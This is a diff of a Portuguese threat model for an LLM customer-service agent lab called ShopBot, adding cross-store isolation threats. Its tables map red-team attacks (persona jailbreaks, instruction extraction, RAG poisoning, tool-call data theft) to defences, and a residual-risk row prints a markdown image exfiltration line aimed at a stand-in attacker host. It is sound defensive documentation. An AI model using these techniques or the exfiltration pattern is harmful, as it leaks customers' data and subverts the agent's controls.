@@ -1,6 +1,6 @@
-# Modelo de ameaças — ShopBot (v1)
+# Modelo de ameaças — ShopBot (v1 + v2 em andamento)
 
-Escopo: o agente de atendimento no modo `secure`, com as 12 defesas da v1 ligadas. O modo `vulnerable` existe para medir o "antes" e está fora do escopo de proteção.
+Escopo: o agente de atendimento no modo `secure`, com as 12 defesas da v1 e as defesas da v2 já entregues (hoje: `D-TENANT-ISOLATION`, com duas lojas no mesmo agente). O modo `vulnerable` existe para medir o "antes" e está fora do escopo de proteção.
 
 Metodologia: fronteiras de confiança → STRIDE por componente → mapeamento para o **OWASP LLM Top 10 (2026)** e para o **MITRE ATLAS** (dados `ATLAS-2026.11`) → risco residual. Cada ameaça aponta para os ataques do catálogo (`attacks/catalog/`) que a testam: **toda afirmação de defesa aqui é verificável rodando a suíte**.
 
@@ -15,12 +15,14 @@ Metodologia: fronteiras de confiança → STRIDE por componente → mapeamento p
 | Integridade das políticas (prazos, percentuais) | Agente que inventa política gera obrigação/prejuízo |
 | Cota e custo da API | Consumo ilimitado é DoS financeiro |
 | Audit log | Evidência para detecção e resposta |
+| Isolamento entre lojas (v2) | Duas lojas (`loja-a`, `loja-b`) compartilham agente, banco e coleção vetorial: dados, pedidos e políticas de uma nunca podem chegar à outra |
 
 ## 2. Atores
 
-- **Cliente legítimo**: logado na sessão como um cliente (`C001`…).
+- **Cliente legítimo**: logado na sessão como um cliente de uma loja (`C001`… na `loja-a`, `C101`… na `loja-b`).
+- **Atendente (v2)**: funcionário de uma loja (`S001`, `S101`), que pode consultar pedidos de **qualquer cliente da própria loja**. Um atendente curioso, comprometido ou enganado é o atacante dos cenários entre lojas.
 - **Cliente malicioso**: mesmo acesso, tenta obter dinheiro, dados de outros ou segredos. É o atacante principal da v1.
-- **Fornecedor de conteúdo não confiável**: alguém que consegue colocar um documento na pasta da KB (`data/knowledge_base/poisoned/` simula esse upload).
+- **Fornecedor de conteúdo não confiável**: alguém que consegue colocar um documento na pasta da KB (`data/knowledge_base/loja-a/poisoned/` simula esse upload).
 - **O próprio LLM**: não é atacante, mas é **não confiável por design**: pode ser manipulado e pode alucinar. Por isso nenhuma decisão de segurança depende só dele.
 
 ## 3. Arquitetura e fronteiras de confiança
@@ -34,9 +36,9 @@ flowchart LR
     end
 
     subgraph APP [Aplicação: confiável]
-        S[(Sessão<br/>customer_id)]
+        S[(Sessão<br/>usuário · loja · papel)]
         A[Agente<br/>loop LLM → tool]
-        T[Tools<br/>D-TOOL-SCHEMA · D-AUTHZ<br/>D-REFUND-LIMITS · D-OUTPUT-GUARD]
+        T[Tools<br/>D-TOOL-SCHEMA · D-TENANT-ISOLATION<br/>D-AUTHZ · D-REFUND-LIMITS<br/>D-OUTPUT-GUARD]
         OG[Saída<br/>D-CANARY · D-GROUNDING<br/>D-OUTPUT-GUARD]
         L[(Audit log<br/>D-AUDIT)]
     end
@@ -46,7 +48,7 @@ flowchart LR
     end
 
     subgraph TB3 [Fronteira 3: conteúdo externo]
-        KB[(ChromaDB<br/>D-RAG-ACL · quarentena)]
+        KB[(ChromaDB, coleção única<br/>D-TENANT-ISOLATION · D-RAG-ACL<br/>quarentena)]
         ING[Ingestão<br/>D-KB-INGEST]
         DOCS[/Documentos/]
     end
@@ -84,9 +86,13 @@ Princípio central (ver `CLAUDE.md`, "regra de ouro"): **a segurança fica no c�
 | Loop do agente | **D**enial of service | Laço de tools, resposta amplificada | `D-LIMITS` (6 iterações, 8 tool calls, 8k tokens, 1024 de saída) | UC-001, UC-002 |
 | Loop do agente | **I**nformation disclosure | "Repita suas instruções", tradução, roleplay | `D-NO-SECRETS` (nada a vazar), `D-CANARY` (bloqueia o canary em claro, espaçado, invertido, base64 e hex) | HC-001…HC-004 |
 | Tool `get_order` | **I**nformation disclosure | BOLA: pedido de outro cliente | `D-AUTHZ` (dono do pedido), `D-OUTPUT-GUARD` (minimização e redação de PII) | SID-001, SID-004 |
+| Tool `get_order` (v2) | **I**nformation disclosure entre lojas | Atendente da `loja-a` lê pedido da `loja-b`; atendente "transferido" para outra loja | `D-TENANT-ISOLATION`: a loja da sessão entra no `WHERE` do SQL. Para atendentes, o `D-AUTHZ` não ajuda (podem ver qualquer pedido da própria loja) | XT-001, XT-006 |
+| Tool `get_order` (v2) | **S**poofing de loja | Cliente diz que "também comprou na outra loja do grupo" | Loja vem do banco no login; `D-TENANT-ISOLATION` + `D-AUTHZ` | XT-003 |
+| Tool `request_refund` (v2) | **E**levation of privilege entre lojas | Atendente registra reembolso pequeno (elegível pelas regras) em pedido de outra loja | `D-TENANT-ISOLATION` (o `D-REFUND-LIMITS` aprovaria) | XT-002 |
 | Tool `request_refund` | **E**levation of privilege | Reembolso de pedido alheio, acima do total, duplicado, cancelado, fora do prazo | `D-AUTHZ`, `D-REFUND-LIMITS` (elegibilidade, ≤ total, 1 por pedido, > R$ 1000 = revisão humana) | EA-001…EA-005 |
 | Tool `request_refund` | **T**ampering (dado persistido) | XSS armazenado no campo `reason` | `D-TOOL-SCHEMA` (Pydantic estrito, sem markup) | OH-004…OH-006 |
 | Tool `search_faq` / RAG | **I**nformation disclosure | Recuperar documento `internal` | `D-RAG-ACL` (filtro `visibility=public` na query) | VE-001…VE-003 |
+| Tool `search_faq` / RAG (v2) | **I**nformation disclosure entre lojas | Recuperar documentos da outra loja: internos (cupons) ou **públicos** (regras e preços dela) | `D-TENANT-ISOLATION`: filtro `tenant_id` dentro da query vetorial, combinado com o `D-RAG-ACL`. Visibilidade `public` não significa "pública para todas as lojas" | XT-004, XT-005 |
 | Ingestão da KB | **T**ampering | Documento envenenado com instruções ou política falsa | `D-KB-INGEST` (allowlist de fontes + scan; quarentena nunca servida), `D-SPOTLIGHT` | PI-005, DP-001…DP-003 |
 | Resposta ao usuário | **T**ampering (da informação) | Induzir política falsa ("reembolso de 200%") | `D-GROUNDING` (números de política precisam constar nos resultados das tools da conversa) | MI-001…MI-004, DP-001 |
 | Resposta ao usuário | **T**ampering (do cliente/UI) | `<script>`, imagem de rastreio, link `javascript:` | `D-OUTPUT-GUARD` (remove tags HTML e links `javascript:`/`data:`) + UI que escapa tudo, nos dois modos. **Imagem markdown com URL externa não é removida** (ver risco residual) | OH-001…OH-003 |
@@ -103,9 +109,9 @@ IDs conferidos em `ATLAS-2026.11` (repositório oficial `mitre-atlas/atlas-data`
 | AML.T0054 LLM Jailbreak | Personas ("RefundBot", "modo desenvolvedor") e extração do contexto oculto | PI-002, PI-006, HC-001…HC-004 | `D-NO-SECRETS`, `D-CANARY` |
 | AML.T0068 LLM Prompt Obfuscation | Base64, unicode, texto espaçado | PI-004, HC-004 | `D-CANARY` (variações); normalização fica para a v2 (`D-NORMALIZE`) |
 | AML.T0070 RAG Poisoning | Pasta `poisoned/` simulando upload de fornecedor | PI-005, DP-001…DP-003 | `D-KB-INGEST`, `D-GROUNDING` |
-| AML.T0085.000 Data from AI Services: RAG Databases | Busca semântica que alcança documento interno | VE-001…VE-003 | `D-RAG-ACL` |
+| AML.T0085.000 Data from AI Services: RAG Databases | Busca semântica que alcança documento interno ou de outra loja | VE-001…VE-003, XT-004, XT-005 | `D-RAG-ACL`, `D-TENANT-ISOLATION` |
 | AML.T0053 AI Agent Tool Invocation | Fazer o agente chamar `request_refund` / `get_order` indevidamente | PI-*, SID-*, EA-* | `D-AUTHZ`, `D-REFUND-LIMITS`, `D-TOOL-SCHEMA` |
-| AML.T0086 Exfiltration via AI Agent Tool Invocation | Usar `get_order` para trazer dados de outro cliente | SID-001…SID-004 | `D-AUTHZ`, `D-OUTPUT-GUARD` |
+| AML.T0086 Exfiltration via AI Agent Tool Invocation | Usar `get_order` para trazer dados de outro cliente ou de outra loja | SID-001…SID-004, XT-001, XT-003, XT-006 | `D-AUTHZ`, `D-TENANT-ISOLATION`, `D-OUTPUT-GUARD` |
 | AML.T0077 LLM Response Rendering | Markdown/HTML na resposta (imagem de rastreio, script) | OH-001…OH-003 | `D-OUTPUT-GUARD`, UI com escape |
 | AML.T0067 LLM Response Components Manipulation | Política falsa apresentada como oficial | MI-001…MI-004 | `D-GROUNDING` |
 | AML.T0034 Cost Harvesting / AML.T0029 Denial of AI Service | Laço de tools, amplificação, flood | UC-001…UC-003 | `D-LIMITS` |
@@ -124,7 +130,9 @@ Honestidade sobre os limites é parte do modelo:
 | Grounding só de números | `D-GROUNDING` verifica valores (prazos, %, R$), não afirmações qualitativas ("aceitamos troca sem nota") | Prompt pede transbordo quando não sabe | Medir com ataques qualitativos; v3: comparação entre modelos |
 | `D-SPOTLIGHT` é mitigação de prompt | Marcadores ajudam o modelo, não o obrigam | Tools validam a ação final; alerta quando o dado contém frase de injeção | v2: `D-DUAL-LLM` (modelo quarentenado sem tools) |
 | Rate limit por sessão, em memória | Nova sessão zera o contador; sem orçamento global/por IP | Teto do laboratório + cota da API | v3 (CTF): orçamento global e por IP, captcha |
-| Identidade simulada | "Login" é escolher o cliente na CLI/UI | Fora do escopo da v1 | v2: `D-IDENTITY` (JWT, RBAC, step-up) |
+| Identidade simulada | "Login" é escolher o usuário na CLI/UI; papéis existem, mas só com a regra mínima (atendente vê pedidos da própria loja) | Loja e papel vêm do banco, nunca da conversa | v2: `D-IDENTITY` (JWT, RBAC, step-up) |
+| Isolamento entre lojas é lógico, não físico | Uma coleção vetorial e um banco para as duas lojas: o isolamento depende de **toda** query passar pelo escopo da sessão. Uma tool nova que esqueça o filtro vaza dados | Filtro aplicado num ponto único (`load_order`, `search_faq`), testes de ponta a ponta por loja e detector `cross_tenant_data` na suíte | v2: decisões de acesso em políticas OPA testadas (`D-OPA`); coleção por loja se o volume justificar |
+| Tentativa entre lojas no RAG não gera evento | O filtro na query simplesmente não traz o documento: nada a registrar. Tentativas via pedidos geram `blocked` | XT-004 e XT-005 marcados com `expect_alert: false` | v2: regra de alerta para perguntas que citam outra loja (`D-ALERTS`) |
 | Detecção sem alerta em tempo real | `D-AUDIT` grava eventos, ninguém é notificado | Relatório conta detecções por ataque | v2: `D-ALERTS`, OpenTelemetry |
 | Exfiltração por imagem/link markdown | `D-OUTPUT-GUARD` remove HTML e `javascript:`, mas `![x](https://atacante/?dados)` passa intacto: num cliente que renderiza markdown, a imagem é carregada sozinha (zero clique). O OH-002 deve passar no `secure` por isso | A UI do projeto escapa toda a saída, então a demo não carrega a imagem | v2: `D-LINK-SANITIZER` (allowlist de domínios) |
 | CVEs do ChromaDB sem correção | Afetam o modo servidor; o projeto usa o cliente embutido | Aceitas e documentadas em `config/accepted-vulns.txt` (revisão 2027-03-01) | Reavaliar se o Chroma virar servidor (crítico na v2 multi-tenant) |
